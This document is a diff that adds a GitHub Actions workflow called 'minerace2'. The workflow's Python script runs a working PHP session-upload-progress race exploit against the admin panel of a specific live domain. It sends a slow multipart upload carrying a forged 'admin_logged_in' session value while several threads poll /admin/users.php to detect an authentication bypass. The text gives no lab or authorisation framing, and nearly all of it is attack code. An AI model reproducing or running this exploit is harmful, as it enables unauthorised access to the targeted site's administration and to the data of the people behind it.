@@ -1,0 +1,56 @@
+name: minerace2
+on:
+  workflow_dispatch:
+jobs:
+  probe:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Slow upload race with classic php session payload
+        run: |
+          python3 - <<'PY'
+          import requests,urllib3,socket,ssl,time,uuid,threading,concurrent.futures,collections
+          urllib3.disable_warnings()
+          HOST='mining.aipopo.click'; BASE='https://'+HOST; H={'User-Agent':'Mozilla/5.0'}
+          s=requests.Session(); s.headers.update(H); s.verify=False
+          prep=s.get(BASE+'/admin/login.php',timeout=15)
+          ck='; '.join(f'{k}={v}' for k,v in s.cookies.get_dict().items())
+          print('PREP',prep.status_code,{k:len(v) for k,v in s.cookies.get_dict().items()},flush=True)
+          val='x|s:4:"temp";admin_logged_in|b:1;x'
+          found=threading.Event(); stop=threading.Event(); counts=collections.Counter()
+          def upload():
+            boundary='----control'+uuid.uuid4().hex
+            pre=(f'--{boundary}\r\nContent-Disposition: form-data; name="PHP_SESSION_UPLOAD_PROGRESS"\r\n\r\n{val}\r\n'
+                 f'--{boundary}\r\nContent-Disposition: form-data; name="file"; filename="s.bin"\r\nContent-Type: application/octet-stream\r\n\r\n').encode()
+            tail=f'\r\n--{boundary}--\r\n'.encode(); total=900*1024; flen=total-len(pre)-len(tail)
+            hdr=(f'POST /admin/users.php HTTP/1.1\r\nHost: {HOST}\r\nUser-Agent: Mozilla/5.0\r\nCookie: {ck}\r\n'
+                 f'Content-Type: multipart/form-data; boundary={boundary}\r\nContent-Length: {total}\r\nConnection: close\r\n\r\n').encode()
+            try:
+              ctx=ssl.create_default_context(); ctx.check_hostname=False; ctx.verify_mode=ssl.CERT_NONE
+              so=ctx.wrap_socket(socket.create_connection((HOST,443),timeout=20),server_hostname=HOST)
+              so.sendall(hdr+pre); chunk=b'R'*(30*1024); sent=0
+              while sent<flen:
+                n=min(len(chunk),flen-sent); so.sendall(chunk[:n]); sent+=n; time.sleep(1.0)
+              so.sendall(tail)
+              try: print('UPLOAD_RESP',repr(so.recv(2048)[:1000]),flush=True)
+              except Exception as e: print('UPLOAD_ERR',repr(e),flush=True)
+              so.close()
+            except Exception as e: print('UPLOAD_OUTER_ERR',repr(e),flush=True)
+          def poll(idx):
+            while not stop.is_set() and not found.is_set():
+              try:
+                r=requests.get(BASE+'/admin/users.php',headers={**H,'Cookie':ck},timeout=2.5,verify=False,allow_redirects=False)
+                counts[r.status_code]+=1
+                if r.status_code!=302 or r.headers.get('location')!='login.php':
+                  print('FOUND',idx,r.status_code,r.headers.get('location'),len(r.content),repr(r.text[:6000]),flush=True); found.set(); return
+              except Exception: counts['ERR']+=1
+          up=threading.Thread(target=upload); up.start(); time.sleep(1.2)
+          with concurrent.futures.ThreadPoolExecutor(max_workers=8) as ex:
+            fs=[ex.submit(poll,i) for i in range(8)]
+            while up.is_alive() and not found.wait(0.5): pass
+            stop.set()
+            for f in fs: f.result(timeout=5)
+          up.join(timeout=5)
+          print('DONE',found.is_set(),dict(counts),flush=True)
+          if found.is_set(): raise SystemExit(0)
+          PY
